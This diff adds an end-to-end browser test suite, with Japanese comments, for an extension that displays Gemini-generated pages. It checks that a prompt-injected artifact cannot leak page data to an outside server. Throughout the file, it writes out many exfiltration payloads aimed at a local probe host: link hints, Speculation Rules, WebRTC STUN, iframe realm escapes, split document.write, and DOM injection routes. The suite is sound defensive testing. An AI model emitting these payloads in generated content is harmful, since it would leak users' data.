@@ -1,0 +1,260 @@
+// E2E: リソースヒントによる、外への通信（#4 の残り）。生成物（プロンプトインジェクションで書かされたもの）が、
+// <link rel="preconnect|prefetch|prerender|modulepreload|preload|stylesheet"> で、ページ由来のデータを URL に載せて、
+// 外のサーバーへ送れないことを、実 Chromium で確かめる。CSP の default-src 'none' は、fetch 系の読み込みを止めるが、
+// preconnect（接続だけ）・dns-prefetch（名前の解決だけ）は、読み込みではないため、対象外かもしれない。そこで、実際に測る。
+// 事前に: npm run build && npx playwright install chromium
+//
+// 外のサーバー（probe）は、接続の数と、要求の URL を数える。接続だけでも、データ（ホスト名・ポート・IP）は伝わる。
+//   H. 生成物の <link>（HTML に書かれたもの）と、スクリプトが作った <link>
+import dgram from "node:dgram";
+import http from "node:http";
+import { findViewerFrame, mockGemini, seedStorage, sendMessage, sleep, tabIdOf } from "./helpers/shared.mjs";
+import { runSuite } from "./helpers/suite.mjs";
+
+const ARTICLE = `<!doctype html><html lang="ja"><head><title>t</title></head><body><main><h1>見出し</h1><p>${"これは検証用の本文です。".repeat(30)}</p></main></body></html>`;
+const serve = (_req, res) => {
+  res.writeHead(200, { "content-type": "text/html; charset=utf-8" });
+  res.end(ARTICLE);
+};
+
+// 外のサーバー。別のポート（＝別のオリジン）。接続の数と、要求を数える。
+const probe = { connections: 0, requests: [] };
+const probeServer = http.createServer((req, res) => {
+  probe.requests.push(req.url);
+  res.writeHead(200, { "content-type": "text/css", "access-control-allow-origin": "*" });
+  res.end("");
+});
+probeServer.on("connection", () => void (probe.connections += 1));
+await new Promise((resolve, reject) => {
+  probeServer.once("error", reject);
+  probeServer.listen(0, "127.0.0.1", resolve);
+});
+const PROBE = `http://127.0.0.1:${probeServer.address().port}`;
+const reset = () => {
+  probe.connections = 0;
+  probe.requests.length = 0;
+};
+
+// UDP の外のサーバー（WebRTC の STUN の確認用）。届いた、パケットの数を数える。
+const udp = { packets: 0 };
+const udpServer = dgram.createSocket("udp4");
+udpServer.on("message", () => void (udp.packets += 1));
+await new Promise((resolve) => udpServer.bind(0, "127.0.0.1", resolve));
+const UDP_PORT = udpServer.address().port;
+
+// 生成物。先頭の <head> に、ヒントを置く。<section> を 1 つ持つ（逐次の表示の経路を通す）。
+const artifact = (head, script = "") =>
+  `<!doctype html><html><head><title>t</title>${head}</head><body><main><section><h1 id="real">結果</h1></section></main>${script ? `<script>${script}</script>` : ""}</body></html>`;
+
+try {
+  await runSuite("hints", { serve, launch: { viewport: { width: 1280, height: 800 } } }, async ({ context, sw, id, check, url, origin }) => {
+    await seedStorage(sw);
+    const sender = await context.newPage();
+    await sender.goto(`chrome-extension://${id}/popup.html`);
+    const send = (msg) => sendMessage(sender, msg);
+
+    // 生成物を表示して、ヒントが働くのを待ち、外のサーバーに届いたものを返す。
+    const trial = async (html, wait = 2500) => {
+      reset();
+      await mockGemini(sw, html);
+      const page = await context.newPage();
+      await page.goto(url("/"));
+      await page.bringToFront();
+      const tabId = await tabIdOf(sw, `${origin}/*`);
+      const started = await send({ type: "START", tabId });
+      await sleep(wait);
+      const shown = !!findViewerFrame(page);
+      await send({ type: "RESTORE", tabId });
+      await page.close();
+      return { status: started.status, shown, connections: probe.connections, requests: [...probe.requests] };
+    };
+
+    // 対照: 何も置かない。外のサーバーに、何も届かない（測定が、他の通信を拾っていない）。
+    {
+      const r = await trial(artifact(""));
+      check("H0: 何も置かないとき、外のサーバーへの接続も要求もない（測定の対照）", r.status === "done" && r.shown && r.connections === 0 && r.requests.length === 0, JSON.stringify(r));
+    }
+
+    // 対照: 実際に、外のサーバーへ届く通信（ページ自身の画像）が、測定で見えること（外の通信が、見落とされていない）。
+    {
+      reset();
+      const page = await context.newPage();
+      await page.goto(url("/"));
+      await page.evaluate((target) => new Promise((resolve) => {
+        const img = new Image();
+        img.onload = img.onerror = resolve;
+        img.src = `${target}/visible.png`;
+      }), PROBE);
+      check("H0: 測定は、外のサーバーへの通信を捉える（ページ自身の画像の要求）", probe.requests.some((u) => u.startsWith("/visible.png")) && probe.connections >= 1, JSON.stringify({ c: probe.connections, r: probe.requests }));
+      await page.close();
+    }
+
+    const HINTS = {
+      "preconnect": `<link rel="preconnect" href="${PROBE}/?d=secret">`,
+      "preconnect（crossorigin）": `<link rel="preconnect" href="${PROBE}/?d=secret" crossorigin>`,
+      "prefetch": `<link rel="prefetch" href="${PROBE}/prefetch?d=secret">`,
+      "prerender": `<link rel="prerender" href="${PROBE}/prerender?d=secret">`,
+      "modulepreload": `<link rel="modulepreload" href="${PROBE}/m.js?d=secret">`,
+      "preload（style）": `<link rel="preload" as="style" href="${PROBE}/preload.css?d=secret">`,
+      "preload（image）": `<link rel="preload" as="image" href="${PROBE}/preload.png?d=secret">`,
+      "preload（fetch）": `<link rel="preload" as="fetch" crossorigin href="${PROBE}/preload.json?d=secret">`,
+      "stylesheet": `<link rel="stylesheet" href="${PROBE}/s.css?d=secret">`,
+      "icon": `<link rel="icon" href="${PROBE}/icon.png?d=secret">`,
+      "Link ヘッダー相当（meta refresh ではない）の preconnect 複数": [1, 2, 3].map((n) => `<link rel="preconnect" href="${PROBE}/?n=${n}">`).join(""),
+    };
+    for (const [name, head] of Object.entries(HINTS)) {
+      const r = await trial(artifact(head));
+      check(`H: HTML の <link> ${name} で、外のサーバーに、接続も要求も届かない`, r.status === "done" && r.shown && r.connections === 0 && r.requests.length === 0, JSON.stringify(r));
+    }
+
+    // <link> 以外の、外への経路の実測。CSP が覆うもの（対照）と、覆わないかもしれないもの（Speculation Rules・WebRTC）。
+    {
+      const others = {
+        "Speculation Rules（prerender・prefetch）": [artifact(`<script type="speculationrules">${JSON.stringify({ prerender: [{ urls: [`${PROBE}/spec-prerender?d=secret`] }], prefetch: [{ urls: [`${PROBE}/spec-prefetch?d=secret`] }] })}</script>`)],
+        "CSP が覆う読み込み（img・svg image・CSS の url と @import・video の poster・object・embed）": [
+          artifact(
+            `<style>@import url("${PROBE}/import.css?d=secret"); body{background:url("${PROBE}/bg.png?d=secret")}</style>`,
+            "",
+          ).replace("<h1", `<img src="${PROBE}/img.png?d=secret"><svg><image href="${PROBE}/svg.png?d=secret"/></svg><video poster="${PROBE}/poster.png?d=secret"></video><object data="${PROBE}/obj?d=secret"></object><embed src="${PROBE}/embed?d=secret"><h1`),
+        ],
+      };
+      for (const [name, [html]] of Object.entries(others)) {
+        const r = await trial(html);
+        check(`H: ${name}で、外のサーバーに、接続も要求も届かない`, r.status === "done" && r.shown && r.connections === 0 && r.requests.length === 0, JSON.stringify(r));
+      }
+    }
+
+    // WebRTC（RTCPeerConnection）の STUN。CSP の connect-src の対象外。ホスト名・ポートに、データを載せて、外へ出せる。
+    {
+      udp.packets = 0;
+      const script = `try { const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:${UDP_PORT}" }] }); pc.createDataChannel("x"); pc.createOffer().then((o) => pc.setLocalDescription(o)); } catch (e) { document.title = "blocked:" + e.name; }`;
+      const r = await trial(artifact("", script), 3500);
+      console.log(`INFO  WebRTC（STUN）: 外の UDP サーバーに届いたパケット = ${udp.packets}`);
+      check("H: WebRTC（RTCPeerConnection）の STUN で、外のサーバーに、パケットが届かない", r.status === "done" && r.shown && udp.packets === 0, `packets=${udp.packets}`);
+    }
+
+    // 新しい実行環境（iframe の window）を作れるか。作れれば、そこでは、こちらが消した RTCPeerConnection も、使える（迂回）。
+    {
+      udp.packets = 0;
+      await mockGemini(sw, artifact("", `
+        const report = {};
+        try {
+          const f = document.createElement("iframe");
+          document.body.append(f);
+          const w = f.contentWindow;
+          report.frame = !!w;
+          report.rtc = !!(w && w.RTCPeerConnection);
+          if (w && w.RTCPeerConnection) {
+            const pc = new w.RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:${UDP_PORT}" }] });
+            pc.createDataChannel("x"); pc.createOffer().then((o) => pc.setLocalDescription(o));
+          }
+        } catch (e) { report.error = e.name; }
+        document.title = "R:" + JSON.stringify(report);`));
+      const page = await context.newPage();
+      await page.goto(url("/"));
+      await page.bringToFront();
+      const tabId = await tabIdOf(sw, `${origin}/*`);
+      await send({ type: "START", tabId });
+      await sleep(3500);
+      const viewer = findViewerFrame(page);
+      const report = viewer ? await viewer.evaluate(() => document.title) : "（viewer なし）";
+      console.log(`INFO  about:blank の iframe（新しい実行環境）: ${report} / 外の UDP サーバーに届いたパケット = ${udp.packets}`);
+      check("H: 新しい実行環境（about:blank の iframe）の RTCPeerConnection は、使えない（CSP の frame-src で止まる）", udp.packets === 0 && !report.includes('"rtc":true'), report);
+      await send({ type: "RESTORE", tabId });
+      await page.close();
+    }
+
+    // 同じ文書の中に、同じオリジンの、新しい window を作る経路が、ほかにないか（作れれば、そこでは、消した API も、足した見張りも、効かない）。
+    {
+      await mockGemini(sw, artifact("", `
+        const routes = {
+          srcdoc: () => { const f = document.createElement("iframe"); f.srcdoc = "<p>x</p>"; document.body.append(f); return f.contentWindow; },
+          javascript: () => { const f = document.createElement("iframe"); f.src = "javascript:void 0"; document.body.append(f); return f.contentWindow; },
+          data: () => { const f = document.createElement("iframe"); f.src = "data:text/html,<p>x</p>"; document.body.append(f); return f.contentWindow; },
+          object: () => { const o = document.createElement("object"); o.data = "about:blank"; document.body.append(o); return o.contentWindow; },
+          embed: () => { const e = document.createElement("embed"); e.src = "about:blank"; document.body.append(e); return e.contentWindow; },
+        };
+        const result = {};
+        for (const [name, make] of Object.entries(routes)) {
+          try { const w = make(); result[name] = w ? (w.RTCPeerConnection === undefined ? "window・RTC なし" : "RTC あり") : "window なし"; } catch (e) { result[name] = e.name; }
+        }
+        document.title = "R:" + JSON.stringify(result);`));
+      const page = await context.newPage();
+      await page.goto(url("/"));
+      await page.bringToFront();
+      const tabId = await tabIdOf(sw, `${origin}/*`);
+      await send({ type: "START", tabId });
+      await sleep(3000);
+      const viewer = findViewerFrame(page);
+      const report = viewer ? await viewer.evaluate(() => document.title) : "（viewer なし）";
+      console.log(`INFO  新しい window を作る経路ごとの結果: ${report}`);
+      check("H: 新しい window を作る経路（srcdoc・javascript:・data:・object・embed）のどれからも、RTCPeerConnection を取り出せない", report.startsWith("R:") && !report.includes("RTC あり"), report);
+      await send({ type: "RESTORE", tabId });
+      await page.close();
+    }
+
+    // 書き込みをまたぐ <link>（閉じていない <link を、次の書き込みで閉じる）。書き込みごとに調べると、すり抜ける。
+    {
+      // (1) 生成物の HTML: 属性の値に </section> を入れて、表示の単位（書き込み）を、タグの途中で分ける。
+      const split = `<!doctype html><html><head><title>t</title></head><body><main><section><h1 id="real">結果</h1><link rel="prerender" href="${PROBE}/split-section?d=</section><section><p>続き</p>">`
+        + `</section></main></body></html>`;
+      const r1 = await trial(split);
+      check("H: タグの途中（属性の値の中の </section>）で、表示の単位が分かれても、<link> は、取り除かれる", r1.status === "done" && r1.connections === 0 && r1.requests.length === 0, JSON.stringify(r1));
+
+      // (2) 生成物のスクリプト: document.write を 2 回に分けて、1 つの <link> にする。
+      const r2 = await trial(artifact("", `document.write('<link rel="prerender" href="${PROBE}/split-write?d='); document.write('secret">');`));
+      check("H: スクリプトの document.write を 2 回に分けて、1 つの <link> にしても、取り除かれる", r2.status === "done" && r2.connections === 0 && r2.requests.length === 0, JSON.stringify(r2));
+    }
+
+    // スクリプトが <link> を作る、あらゆる経路（rel="prerender"。要求の URL まで届くので、いちばん重い）。どれも、足せない。
+    {
+      const ROUTES = `
+        const U = (name) => ${JSON.stringify(PROBE)} + "/route-" + name + "?d=secret";
+        const tag = (name) => '<link rel="prerender" href="' + U(name) + '">';
+        const result = {};
+        const attempt = (name, run) => { try { run(); result[name] = "ok"; } catch (e) { result[name] = e.name; } };
+        attempt("createElement", () => { const l = document.createElement("link"); l.rel = "prerender"; l.href = U("createElement"); document.head.append(l); });
+        attempt("createElement（大文字）", () => { const l = document.createElement("LINK"); l.setAttribute("rel", "prerender"); l.setAttribute("href", U("createElementUpper")); document.head.append(l); });
+        attempt("createElementNS", () => { const l = document.createElementNS("http://www.w3.org/1999/xhtml", "link"); l.setAttribute("rel", "prerender"); l.setAttribute("href", U("createElementNS")); document.head.append(l); });
+        attempt("innerHTML", () => { const d = document.createElement("div"); d.innerHTML = tag("innerHTML"); document.body.append(d); });
+        attempt("outerHTML", () => { const d = document.createElement("div"); document.body.append(d); d.outerHTML = tag("outerHTML"); });
+        attempt("insertAdjacentHTML", () => { document.body.insertAdjacentHTML("beforeend", tag("insertAdjacentHTML")); });
+        attempt("template", () => { const t = document.createElement("template"); t.innerHTML = tag("template"); document.body.append(t.content); });
+        attempt("createContextualFragment", () => { document.body.append(document.createRange().createContextualFragment(tag("contextual"))); });
+        attempt("DOMParser（html）", () => { const d = new DOMParser().parseFromString("<!doctype html><html><head>" + tag("domparser") + "</head></html>", "text/html"); for (const l of d.querySelectorAll("link")) document.head.append(l); });
+        attempt("DOMParser（xml）", () => { const d = new DOMParser().parseFromString('<root xmlns="http://www.w3.org/1999/xhtml">' + tag("domparserxml") + "</root>", "application/xhtml+xml"); for (const l of d.getElementsByTagName("link")) document.head.append(document.importNode(l, true)); });
+        attempt("setHTMLUnsafe", () => { const d = document.createElement("div"); d.setHTMLUnsafe(tag("setHTMLUnsafe")); document.body.append(d); });
+        attempt("parseHTMLUnsafe", () => { const d = Document.parseHTMLUnsafe("<head>" + tag("parseHTMLUnsafe") + "</head>"); for (const l of d.querySelectorAll("link")) document.head.append(l); });
+        attempt("shadow innerHTML", () => { const d = document.createElement("div"); document.body.append(d); d.attachShadow({ mode: "open" }).innerHTML = tag("shadow"); });
+        attempt("customElements（extends: link）", () => { customElements.define("x-link", class extends HTMLLinkElement {}, { extends: "link" }); const l = document.createElement("link", { is: "x-link" }); l.rel = "prerender"; l.href = U("custom"); document.head.append(l); });
+        attempt("document.write", () => { document.write(tag("write")); });
+        document.title = "R:" + JSON.stringify(result);`;
+      reset();
+      await mockGemini(sw, artifact("", ROUTES));
+      const page = await context.newPage();
+      await page.goto(url("/"));
+      await page.bringToFront();
+      const tabId = await tabIdOf(sw, `${origin}/*`);
+      await send({ type: "START", tabId });
+      await sleep(3500);
+      const viewer = findViewerFrame(page);
+      const report = viewer ? await viewer.evaluate(() => document.title) : "（viewer なし）";
+      console.log(`INFO  <link> を作る経路ごとの結果: ${report}`);
+      check("H: <link> を作るあらゆる経路（createElement・innerHTML・outerHTML・insertAdjacentHTML・template・DOMParser・setHTMLUnsafe・shadow・customElements・document.write ほか）で、prerender の要求も接続も、外のサーバーに届かない", probe.requests.length === 0 && probe.connections === 0, JSON.stringify({ connections: probe.connections, requests: probe.requests }));
+      await send({ type: "RESTORE", tabId });
+      await page.close();
+    }
+
+    // 実行時に、スクリプトが作った <link>（HTML の文字列の検査では、止められない経路）
+    const SCRIPT_HINTS = ["preconnect", "prefetch", "prerender", "modulepreload", "dns-prefetch"];
+    {
+      const script = `for (const rel of ${JSON.stringify(SCRIPT_HINTS)}) { const l = document.createElement("link"); l.rel = rel; l.href = ${JSON.stringify(PROBE)} + "/js-" + rel + "?d=secret"; document.head.append(l); }`;
+      const r = await trial(artifact("", script));
+      check("H: スクリプトが作った <link>（preconnect・prefetch・prerender・modulepreload・dns-prefetch）で、外のサーバーに、接続も要求も届かない", r.status === "done" && r.shown && r.connections === 0 && r.requests.length === 0, JSON.stringify(r));
+    }
+  });
+} finally {
+  probeServer.closeAllConnections?.();
+  await new Promise((resolve) => probeServer.close(() => resolve()));
+  await new Promise((resolve) => udpServer.close(() => resolve()));
+}
